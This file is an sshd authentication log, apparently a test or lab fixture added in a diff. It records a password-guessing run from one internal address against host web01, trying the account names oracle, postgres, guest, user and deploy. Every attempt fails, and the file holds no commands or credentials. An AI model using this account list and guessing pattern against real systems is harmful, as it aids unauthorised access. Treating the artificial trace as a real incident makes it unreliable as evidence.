+2026-12-03T21:00:59.646571+00:00 web01 sshd[2071]: Failed password for invalid user oracle from 172.22.0.2 port 35720 ssh2
+2026-12-03T21:01:00.032126+00:00 web01 sshd[2063]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:00.044221+00:00 web01 sshd[2065]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:00.064405+00:00 web01 sshd[2067]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:00.125401+00:00 web01 sshd[2071]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:02.164597+00:00 web01 sshd[2063]: Failed password for invalid user oracle from 172.22.0.2 port 35694 ssh2
+2026-12-03T21:01:02.176141+00:00 web01 sshd[2065]: Failed password for invalid user oracle from 172.22.0.2 port 35698 ssh2
+2026-12-03T21:01:02.196788+00:00 web01 sshd[2067]: Failed password for invalid user oracle from 172.22.0.2 port 35708 ssh2
+2026-12-03T21:01:02.233097+00:00 web01 sshd[2063]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:02.245307+00:00 web01 sshd[2065]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:02.256641+00:00 web01 sshd[2071]: Failed password for invalid user oracle from 172.22.0.2 port 35720 ssh2
+2026-12-03T21:01:02.265197+00:00 web01 sshd[2067]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:02.327149+00:00 web01 sshd[2071]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:03.637068+00:00 web01 sshd[2063]: Failed password for invalid user oracle from 172.22.0.2 port 35694 ssh2
+2026-12-03T21:01:03.650774+00:00 web01 sshd[2065]: Failed password for invalid user oracle from 172.22.0.2 port 35698 ssh2
+2026-12-03T21:01:03.669004+00:00 web01 sshd[2067]: Failed password for invalid user oracle from 172.22.0.2 port 35708 ssh2
+2026-12-03T21:01:03.732060+00:00 web01 sshd[2071]: Failed password for invalid user oracle from 172.22.0.2 port 35720 ssh2
+2026-12-03T21:01:04.434189+00:00 web01 sshd[2063]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:04.446436+00:00 web01 sshd[2065]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:04.466161+00:00 web01 sshd[2067]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:04.528663+00:00 web01 sshd[2071]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:06.115252+00:00 web01 sshd[2063]: Failed password for invalid user oracle from 172.22.0.2 port 35694 ssh2
+2026-12-03T21:01:06.127249+00:00 web01 sshd[2065]: Failed password for invalid user oracle from 172.22.0.2 port 35698 ssh2
+2026-12-03T21:01:06.146995+00:00 web01 sshd[2067]: Failed password for invalid user oracle from 172.22.0.2 port 35708 ssh2
+2026-12-03T21:01:06.209694+00:00 web01 sshd[2071]: Failed password for invalid user oracle from 172.22.0.2 port 35720 ssh2
+2026-12-03T21:01:06.635445+00:00 web01 sshd[2063]: Received disconnect from 172.22.0.2 port 35694:11: Bye Bye [preauth]
+2026-12-03T21:01:06.635484+00:00 web01 sshd[2063]: Disconnected from invalid user oracle 172.22.0.2 port 35694 [preauth]
+2026-12-03T21:01:06.635635+00:00 web01 sshd[2063]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.635677+00:00 web01 sshd[2063]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:06.647193+00:00 web01 sshd[2065]: Received disconnect from 172.22.0.2 port 35698:11: Bye Bye [preauth]
+2026-12-03T21:01:06.647236+00:00 web01 sshd[2065]: Disconnected from invalid user oracle 172.22.0.2 port 35698 [preauth]
+2026-12-03T21:01:06.647406+00:00 web01 sshd[2065]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.647422+00:00 web01 sshd[2065]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:06.666908+00:00 web01 sshd[2067]: Received disconnect from 172.22.0.2 port 35708:11: Bye Bye [preauth]
+2026-12-03T21:01:06.666935+00:00 web01 sshd[2067]: Disconnected from invalid user oracle 172.22.0.2 port 35708 [preauth]
+2026-12-03T21:01:06.667152+00:00 web01 sshd[2067]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.667172+00:00 web01 sshd[2067]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:06.689328+00:00 web01 sshd[2287]: Invalid user postgres from 172.22.0.2 port 44126
+2026-12-03T21:01:06.690458+00:00 web01 sshd[2287]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:06.690482+00:00 web01 sshd[2287]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.697462+00:00 web01 sshd[2289]: Invalid user postgres from 172.22.0.2 port 44130
+2026-12-03T21:01:06.698500+00:00 web01 sshd[2289]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:06.698523+00:00 web01 sshd[2289]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.723222+00:00 web01 sshd[2291]: Invalid user postgres from 172.22.0.2 port 44134
+2026-12-03T21:01:06.724427+00:00 web01 sshd[2291]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:06.724455+00:00 web01 sshd[2291]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.729631+00:00 web01 sshd[2071]: Received disconnect from 172.22.0.2 port 35720:11: Bye Bye [preauth]
+2026-12-03T21:01:06.729655+00:00 web01 sshd[2071]: Disconnected from invalid user oracle 172.22.0.2 port 35720 [preauth]
+2026-12-03T21:01:06.729838+00:00 web01 sshd[2071]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:06.729857+00:00 web01 sshd[2071]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:06.785386+00:00 web01 sshd[2295]: Invalid user postgres from 172.22.0.2 port 44144
+2026-12-03T21:01:06.786580+00:00 web01 sshd[2295]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:06.786612+00:00 web01 sshd[2295]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:08.976662+00:00 web01 sshd[2287]: Failed password for invalid user postgres from 172.22.0.2 port 44126 ssh2
+2026-12-03T21:01:08.986626+00:00 web01 sshd[2289]: Failed password for invalid user postgres from 172.22.0.2 port 44130 ssh2
+2026-12-03T21:01:09.012737+00:00 web01 sshd[2291]: Failed password for invalid user postgres from 172.22.0.2 port 44134 ssh2
+2026-12-03T21:01:09.074662+00:00 web01 sshd[2295]: Failed password for invalid user postgres from 172.22.0.2 port 44144 ssh2
+2026-12-03T21:01:10.078036+00:00 web01 sshd[2287]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:10.090702+00:00 web01 sshd[2289]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:10.109443+00:00 web01 sshd[2291]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:10.171486+00:00 web01 sshd[2295]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:12.251072+00:00 web01 sshd[2287]: Failed password for invalid user postgres from 172.22.0.2 port 44126 ssh2
+2026-12-03T21:01:12.264244+00:00 web01 sshd[2289]: Failed password for invalid user postgres from 172.22.0.2 port 44130 ssh2
+2026-12-03T21:01:12.282123+00:00 web01 sshd[2291]: Failed password for invalid user postgres from 172.22.0.2 port 44134 ssh2
+2026-12-03T21:01:12.344081+00:00 web01 sshd[2295]: Failed password for invalid user postgres from 172.22.0.2 port 44144 ssh2
+2026-12-03T21:01:13.463826+00:00 web01 sshd[2287]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:13.476328+00:00 web01 sshd[2289]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:13.496142+00:00 web01 sshd[2291]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:13.557263+00:00 web01 sshd[2295]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:16.048020+00:00 web01 sshd[2287]: Failed password for invalid user postgres from 172.22.0.2 port 44126 ssh2
+2026-12-03T21:01:16.060258+00:00 web01 sshd[2289]: Failed password for invalid user postgres from 172.22.0.2 port 44130 ssh2
+2026-12-03T21:01:16.080075+00:00 web01 sshd[2291]: Failed password for invalid user postgres from 172.22.0.2 port 44134 ssh2
+2026-12-03T21:01:16.141343+00:00 web01 sshd[2295]: Failed password for invalid user postgres from 172.22.0.2 port 44144 ssh2
+2026-12-03T21:01:16.849297+00:00 web01 sshd[2287]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:16.862121+00:00 web01 sshd[2289]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:16.881575+00:00 web01 sshd[2291]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:16.942845+00:00 web01 sshd[2295]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:18.508843+00:00 web01 sshd[2287]: Failed password for invalid user postgres from 172.22.0.2 port 44126 ssh2
+2026-12-03T21:01:18.522870+00:00 web01 sshd[2289]: Failed password for invalid user postgres from 172.22.0.2 port 44130 ssh2
+2026-12-03T21:01:18.542371+00:00 web01 sshd[2291]: Failed password for invalid user postgres from 172.22.0.2 port 44134 ssh2
+2026-12-03T21:01:18.546387+00:00 web01 sshd[2287]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:18.558438+00:00 web01 sshd[2289]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:18.574882+00:00 web01 sshd[2291]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:18.605227+00:00 web01 sshd[2295]: Failed password for invalid user postgres from 172.22.0.2 port 44144 ssh2
+2026-12-03T21:01:18.636286+00:00 web01 sshd[2295]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:20.814595+00:00 web01 sshd[2287]: Failed password for invalid user postgres from 172.22.0.2 port 44126 ssh2
+2026-12-03T21:01:20.826493+00:00 web01 sshd[2289]: Failed password for invalid user postgres from 172.22.0.2 port 44130 ssh2
+2026-12-03T21:01:20.842938+00:00 web01 sshd[2291]: Failed password for invalid user postgres from 172.22.0.2 port 44134 ssh2
+2026-12-03T21:01:20.904699+00:00 web01 sshd[2295]: Failed password for invalid user postgres from 172.22.0.2 port 44144 ssh2
+2026-12-03T21:01:21.932198+00:00 web01 sshd[2287]: Received disconnect from 172.22.0.2 port 44126:11: Bye Bye [preauth]
+2026-12-03T21:01:21.932231+00:00 web01 sshd[2287]: Disconnected from invalid user postgres 172.22.0.2 port 44126 [preauth]
+2026-12-03T21:01:21.932440+00:00 web01 sshd[2287]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:21.932453+00:00 web01 sshd[2287]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:21.944351+00:00 web01 sshd[2289]: Received disconnect from 172.22.0.2 port 44130:11: Bye Bye [preauth]
+2026-12-03T21:01:21.944383+00:00 web01 sshd[2289]: Disconnected from invalid user postgres 172.22.0.2 port 44130 [preauth]
+2026-12-03T21:01:21.944565+00:00 web01 sshd[2289]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:21.944574+00:00 web01 sshd[2289]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:21.960598+00:00 web01 sshd[2291]: Received disconnect from 172.22.0.2 port 44134:11: Bye Bye [preauth]
+2026-12-03T21:01:21.960623+00:00 web01 sshd[2291]: Disconnected from invalid user postgres 172.22.0.2 port 44134 [preauth]
+2026-12-03T21:01:21.960780+00:00 web01 sshd[2291]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:21.960797+00:00 web01 sshd[2291]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:21.985691+00:00 web01 sshd[2593]: Invalid user guest from 172.22.0.2 port 60876
+2026-12-03T21:01:21.986883+00:00 web01 sshd[2593]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:21.986911+00:00 web01 sshd[2593]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:21.997628+00:00 web01 sshd[2595]: Invalid user guest from 172.22.0.2 port 60878
+2026-12-03T21:01:21.998684+00:00 web01 sshd[2595]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:21.998709+00:00 web01 sshd[2595]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:22.013788+00:00 web01 sshd[2599]: Invalid user guest from 172.22.0.2 port 60890
+2026-12-03T21:01:22.014927+00:00 web01 sshd[2599]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:22.014959+00:00 web01 sshd[2599]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:22.021979+00:00 web01 sshd[2295]: Received disconnect from 172.22.0.2 port 44144:11: Bye Bye [preauth]
+2026-12-03T21:01:22.022005+00:00 web01 sshd[2295]: Disconnected from invalid user postgres 172.22.0.2 port 44144 [preauth]
+2026-12-03T21:01:22.022256+00:00 web01 sshd[2295]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:22.022270+00:00 web01 sshd[2295]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:22.073296+00:00 web01 sshd[2601]: Invalid user guest from 172.22.0.2 port 60898
+2026-12-03T21:01:22.074366+00:00 web01 sshd[2601]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:22.074392+00:00 web01 sshd[2601]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:23.668101+00:00 web01 sshd[2593]: Failed password for invalid user guest from 172.22.0.2 port 60876 ssh2
+2026-12-03T21:01:23.679760+00:00 web01 sshd[2595]: Failed password for invalid user guest from 172.22.0.2 port 60878 ssh2
+2026-12-03T21:01:24.167386+00:00 web01 sshd[2599]: Failed password for invalid user guest from 172.22.0.2 port 60890 ssh2
+2026-12-03T21:01:24.226910+00:00 web01 sshd[2601]: Failed password for invalid user guest from 172.22.0.2 port 60898 ssh2
+2026-12-03T21:01:24.296777+00:00 web01 sshd[2593]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:24.309141+00:00 web01 sshd[2595]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:24.325379+00:00 web01 sshd[2599]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:24.384734+00:00 web01 sshd[2601]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:26.389252+00:00 web01 sshd[2593]: Failed password for invalid user guest from 172.22.0.2 port 60876 ssh2
+2026-12-03T21:01:26.401068+00:00 web01 sshd[2595]: Failed password for invalid user guest from 172.22.0.2 port 60878 ssh2
+2026-12-03T21:01:26.417361+00:00 web01 sshd[2599]: Failed password for invalid user guest from 172.22.0.2 port 60890 ssh2
+2026-12-03T21:01:26.477026+00:00 web01 sshd[2601]: Failed password for invalid user guest from 172.22.0.2 port 60898 ssh2
+2026-12-03T21:01:26.607325+00:00 web01 sshd[2593]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:26.620344+00:00 web01 sshd[2595]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:26.636174+00:00 web01 sshd[2599]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:26.696114+00:00 web01 sshd[2601]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:28.308365+00:00 web01 sshd[2593]: Failed password for invalid user guest from 172.22.0.2 port 60876 ssh2
+2026-12-03T21:01:28.321234+00:00 web01 sshd[2595]: Failed password for invalid user guest from 172.22.0.2 port 60878 ssh2
+2026-12-03T21:01:28.337058+00:00 web01 sshd[2599]: Failed password for invalid user guest from 172.22.0.2 port 60890 ssh2
+2026-12-03T21:01:28.396919+00:00 web01 sshd[2601]: Failed password for invalid user guest from 172.22.0.2 port 60898 ssh2
+2026-12-03T21:01:28.918883+00:00 web01 sshd[2593]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:28.930895+00:00 web01 sshd[2595]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:28.946569+00:00 web01 sshd[2599]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:29.006849+00:00 web01 sshd[2601]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:30.556557+00:00 web01 sshd[2593]: Failed password for invalid user guest from 172.22.0.2 port 60876 ssh2
+2026-12-03T21:01:30.568653+00:00 web01 sshd[2595]: Failed password for invalid user guest from 172.22.0.2 port 60878 ssh2
+2026-12-03T21:01:30.584216+00:00 web01 sshd[2599]: Failed password for invalid user guest from 172.22.0.2 port 60890 ssh2
+2026-12-03T21:01:31.116072+00:00 web01 sshd[2601]: Failed password for invalid user guest from 172.22.0.2 port 60898 ssh2
+2026-12-03T21:01:31.227305+00:00 web01 sshd[2593]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:31.238152+00:00 web01 sshd[2595]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:31.253825+00:00 web01 sshd[2599]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:31.314455+00:00 web01 sshd[2601]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:33.613517+00:00 web01 sshd[2593]: Failed password for invalid user guest from 172.22.0.2 port 60876 ssh2
+2026-12-03T21:01:33.626929+00:00 web01 sshd[2595]: Failed password for invalid user guest from 172.22.0.2 port 60878 ssh2
+2026-12-03T21:01:33.642129+00:00 web01 sshd[2599]: Failed password for invalid user guest from 172.22.0.2 port 60890 ssh2
+2026-12-03T21:01:33.702685+00:00 web01 sshd[2601]: Failed password for invalid user guest from 172.22.0.2 port 60898 ssh2
+2026-12-03T21:01:35.847833+00:00 web01 sshd[2593]: Received disconnect from 172.22.0.2 port 60876:11: Bye Bye [preauth]
+2026-12-03T21:01:35.847870+00:00 web01 sshd[2593]: Disconnected from invalid user guest 172.22.0.2 port 60876 [preauth]
+2026-12-03T21:01:35.848053+00:00 web01 sshd[2593]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.848070+00:00 web01 sshd[2593]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:35.859439+00:00 web01 sshd[2595]: Received disconnect from 172.22.0.2 port 60878:11: Bye Bye [preauth]
+2026-12-03T21:01:35.859462+00:00 web01 sshd[2595]: Disconnected from invalid user guest 172.22.0.2 port 60878 [preauth]
+2026-12-03T21:01:35.859632+00:00 web01 sshd[2595]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.859645+00:00 web01 sshd[2595]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:35.875795+00:00 web01 sshd[2599]: Received disconnect from 172.22.0.2 port 60890:11: Bye Bye [preauth]
+2026-12-03T21:01:35.875855+00:00 web01 sshd[2599]: Disconnected from invalid user guest 172.22.0.2 port 60890 [preauth]
+2026-12-03T21:01:35.875987+00:00 web01 sshd[2599]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.876002+00:00 web01 sshd[2599]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:35.910435+00:00 web01 sshd[2878]: Invalid user user from 172.22.0.2 port 46944
+2026-12-03T21:01:35.911617+00:00 web01 sshd[2878]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:35.911656+00:00 web01 sshd[2878]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.915394+00:00 web01 sshd[2879]: Invalid user user from 172.22.0.2 port 46946
+2026-12-03T21:01:35.916533+00:00 web01 sshd[2879]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:35.916567+00:00 web01 sshd[2879]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.930154+00:00 web01 sshd[2884]: Invalid user user from 172.22.0.2 port 46952
+2026-12-03T21:01:35.931614+00:00 web01 sshd[2884]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:35.931660+00:00 web01 sshd[2884]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.936449+00:00 web01 sshd[2601]: Received disconnect from 172.22.0.2 port 60898:11: Bye Bye [preauth]
+2026-12-03T21:01:35.936480+00:00 web01 sshd[2601]: Disconnected from invalid user guest 172.22.0.2 port 60898 [preauth]
+2026-12-03T21:01:35.936672+00:00 web01 sshd[2601]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:35.936696+00:00 web01 sshd[2601]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:35.998218+00:00 web01 sshd[2886]: Invalid user user from 172.22.0.2 port 46956
+2026-12-03T21:01:35.999559+00:00 web01 sshd[2886]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:35.999589+00:00 web01 sshd[2886]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:37.848627+00:00 web01 sshd[2878]: Failed password for invalid user user from 172.22.0.2 port 46944 ssh2
+2026-12-03T21:01:37.853261+00:00 web01 sshd[2879]: Failed password for invalid user user from 172.22.0.2 port 46946 ssh2
+2026-12-03T21:01:37.868338+00:00 web01 sshd[2884]: Failed password for invalid user user from 172.22.0.2 port 46952 ssh2
+2026-12-03T21:01:37.936166+00:00 web01 sshd[2886]: Failed password for invalid user user from 172.22.0.2 port 46956 ssh2
+2026-12-03T21:01:38.014602+00:00 web01 sshd[2878]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:38.025163+00:00 web01 sshd[2879]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:38.035231+00:00 web01 sshd[2884]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:38.104087+00:00 web01 sshd[2886]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:39.695460+00:00 web01 sshd[2878]: Failed password for invalid user user from 172.22.0.2 port 46944 ssh2
+2026-12-03T21:01:39.705781+00:00 web01 sshd[2879]: Failed password for invalid user user from 172.22.0.2 port 46946 ssh2
+2026-12-03T21:01:39.716181+00:00 web01 sshd[2884]: Failed password for invalid user user from 172.22.0.2 port 46952 ssh2
+2026-12-03T21:01:39.784930+00:00 web01 sshd[2886]: Failed password for invalid user user from 172.22.0.2 port 46956 ssh2
+2026-12-03T21:01:40.117992+00:00 web01 sshd[2878]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:40.131158+00:00 web01 sshd[2879]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:40.139042+00:00 web01 sshd[2884]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:40.207524+00:00 web01 sshd[2886]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:41.737609+00:00 web01 sshd[2878]: Failed password for invalid user user from 172.22.0.2 port 46944 ssh2
+2026-12-03T21:01:41.752003+00:00 web01 sshd[2879]: Failed password for invalid user user from 172.22.0.2 port 46946 ssh2
+2026-12-03T21:01:41.760321+00:00 web01 sshd[2884]: Failed password for invalid user user from 172.22.0.2 port 46952 ssh2
+2026-12-03T21:01:41.828401+00:00 web01 sshd[2886]: Failed password for invalid user user from 172.22.0.2 port 46956 ssh2
+2026-12-03T21:01:42.221702+00:00 web01 sshd[2878]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:42.232462+00:00 web01 sshd[2879]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:42.243748+00:00 web01 sshd[2884]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:42.311392+00:00 web01 sshd[2886]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:44.454287+00:00 web01 sshd[2878]: Failed password for invalid user user from 172.22.0.2 port 46944 ssh2
+2026-12-03T21:01:44.464941+00:00 web01 sshd[2879]: Failed password for invalid user user from 172.22.0.2 port 46946 ssh2
+2026-12-03T21:01:44.476352+00:00 web01 sshd[2884]: Failed password for invalid user user from 172.22.0.2 port 46952 ssh2
+2026-12-03T21:01:44.544024+00:00 web01 sshd[2886]: Failed password for invalid user user from 172.22.0.2 port 46956 ssh2
+2026-12-03T21:01:46.431584+00:00 web01 sshd[2878]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:46.443949+00:00 web01 sshd[2879]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:46.454158+00:00 web01 sshd[2884]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:46.518065+00:00 web01 sshd[2886]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:01:48.544411+00:00 web01 sshd[2878]: Failed password for invalid user user from 172.22.0.2 port 46944 ssh2
+2026-12-03T21:01:48.556510+00:00 web01 sshd[2879]: Failed password for invalid user user from 172.22.0.2 port 46946 ssh2
+2026-12-03T21:01:48.568799+00:00 web01 sshd[2884]: Failed password for invalid user user from 172.22.0.2 port 46952 ssh2
+2026-12-03T21:01:48.630534+00:00 web01 sshd[2886]: Failed password for invalid user user from 172.22.0.2 port 46956 ssh2
+2026-12-03T21:01:50.638256+00:00 web01 sshd[2878]: Received disconnect from 172.22.0.2 port 46944:11: Bye Bye [preauth]
+2026-12-03T21:01:50.638284+00:00 web01 sshd[2878]: Disconnected from invalid user user 172.22.0.2 port 46944 [preauth]
+2026-12-03T21:01:50.638497+00:00 web01 sshd[2878]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:50.638515+00:00 web01 sshd[2878]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:50.650294+00:00 web01 sshd[2879]: Received disconnect from 172.22.0.2 port 46946:11: Bye Bye [preauth]
+2026-12-03T21:01:50.650326+00:00 web01 sshd[2879]: Disconnected from invalid user user 172.22.0.2 port 46946 [preauth]
+2026-12-03T21:01:50.650420+00:00 web01 sshd[2879]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:50.650437+00:00 web01 sshd[2879]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:50.661127+00:00 web01 sshd[2884]: Received disconnect from 172.22.0.2 port 46952:11: Bye Bye [preauth]
+2026-12-03T21:01:50.661162+00:00 web01 sshd[2884]: Disconnected from invalid user user 172.22.0.2 port 46952 [preauth]
+2026-12-03T21:01:50.661328+00:00 web01 sshd[2884]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:50.661348+00:00 web01 sshd[2884]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:50.724622+00:00 web01 sshd[2886]: Received disconnect from 172.22.0.2 port 46956:11: Bye Bye [preauth]
+2026-12-03T21:01:50.724628+00:00 web01 sshd[3176]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:01:50.724702+00:00 web01 sshd[2886]: Disconnected from invalid user user 172.22.0.2 port 46956 [preauth]
+2026-12-03T21:01:50.724954+00:00 web01 sshd[2886]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:01:50.724998+00:00 web01 sshd[2886]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:01:50.751603+00:00 web01 sshd[3178]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:01:50.756160+00:00 web01 sshd[3179]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:01:50.818144+00:00 web01 sshd[3182]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:01:52.385647+00:00 web01 sshd[3176]: Failed password for deploy from 172.22.0.2 port 34960 ssh2
+2026-12-03T21:01:52.412578+00:00 web01 sshd[3178]: Failed password for deploy from 172.22.0.2 port 34962 ssh2
